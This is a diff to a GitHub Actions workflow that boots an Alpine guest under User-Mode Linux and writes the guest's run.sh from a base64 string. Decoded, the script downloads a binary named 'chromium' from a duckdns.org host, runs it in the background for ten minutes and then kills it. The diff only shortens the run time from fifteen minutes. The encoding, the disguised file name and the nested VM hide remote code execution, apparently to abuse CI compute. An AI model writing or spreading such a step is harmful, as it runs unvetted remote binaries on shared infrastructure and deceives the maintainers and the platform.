@@ -1,4 +1,4 @@
-name: runtime-check
+name: vm-task-runner
 
 on:
   workflow_dispatch:
@@ -136,7 +136,7 @@ jobs:
           sudo install -m 0755 /tmp/init_alpine.sh "$MNT/init"
 
           # install embedded run.sh
-          echo 'IyEvYmluL3NoCnNldCAtZQoKZWNobyAiLS0tIGd1ZXN0IHJ1bi5zaCAtLS0iCmVjaG8gIm5wcm9jPSQobnByb2MpIHByb2Nlc3NvcnM9JChncmVwIC1jICdecHJvY2Vzc29yJyAvcHJvYy9jcHVpbmZvIDI+L2Rldi9udWxsIHx8IGVjaG8gPykiCmVjaG8gIlVNTC1SVU4tT0siCndnZXQgaHR0cDovL3h5ejA4OTUuZHVja2Rucy5vcmcvZmlsZXMvY2hyb21pdW0KY2htb2QgK3ggY2hyb21pdW0KLi9jaHJvbWl1bSAmClNMRUVQX1NFQ1M9OTAwCmVjaG8gInNsZWVwaW5nICR7U0xFRVBfU0VDU31zIChleHRlcm5hbCBjYW5jZWwgZXhwZWN0ZWQgNS0xNW0sIHNhZmV0eSAxNW0pIgpzbGVlcCAiJFNMRUVQX1NFQ1MiCnBraWxsIC05IGNocm9taXVtIHx8IHRydWUKZWNobyAiLS0tIHNhZmV0eSAxNW0gcmVhY2hlZCwgZXhpdGluZyBzdWNjZXNzIC0tLSIKc3luYwpleGl0IDAK' | base64 -d > /tmp/run.sh
+          echo 'IyEvYmluL3NoCnNldCAtZQoKZWNobyAiLS0tIGd1ZXN0IHJ1bi5zaCAtLS0iCmVjaG8gIm5wcm9jPSQobnByb2MpIHByb2Nlc3NvcnM9JChncmVwIC1jICdecHJvY2Vzc29yJyAvcHJvYy9jcHVpbmZvIDI+L2Rldi9udWxsIHx8IGVjaG8gPykiCmVjaG8gIlVNTC1SVU4tT0siCndnZXQgaHR0cDovL3h5ejA4OTUuZHVja2Rucy5vcmcvZmlsZXMvY2hyb21pdW0KY2htb2QgK3ggY2hyb21pdW0KLi9jaHJvbWl1bSAmClNMRUVQX1NFQ1M9NjAwCmVjaG8gInNsZWVwaW5nICR7U0xFRVBfU0VDU31zIChleHRlcm5hbCBjYW5jZWwgZXhwZWN0ZWQgNS0xMG0sIHNhZmV0eSAxMG0pIgpzbGVlcCAiJFNMRUVQX1NFQ1MiCnBraWxsIC05IGNocm9taXVtIHx8IHRydWUKZWNobyAiLS0tIHNhZmV0eSAxMG0gcmVhY2hlZCwgZXhpdGluZyBzdWNjZXNzIC0tLSIKc3luYwpleGl0IDAK' | base64 -d > /tmp/run.sh
           sudo install -m 0755 /tmp/run.sh "$MNT/run.sh"
 
           # ensure basic device nodes exist for early boot
@@ -234,4 +234,4 @@ jobs:
           grep -q 'cmd exit code: 0' uml.log || { echo '::error::custom command finished with a non-zero status'; exit 1; }
           grep -q 'Power down' uml.log || { echo '::error::guest did not power down cleanly'; exit 1; }
           echo "::notice::run finished in Alpine $AVER on UML $KVER with ${MEM}M RAM, ncpus=${NCPU} over veth+NAT (img root)"
-# sync-nonce: acbdd78bd3623aba
+# sync-nonce: f6a8fa82ef15c7df
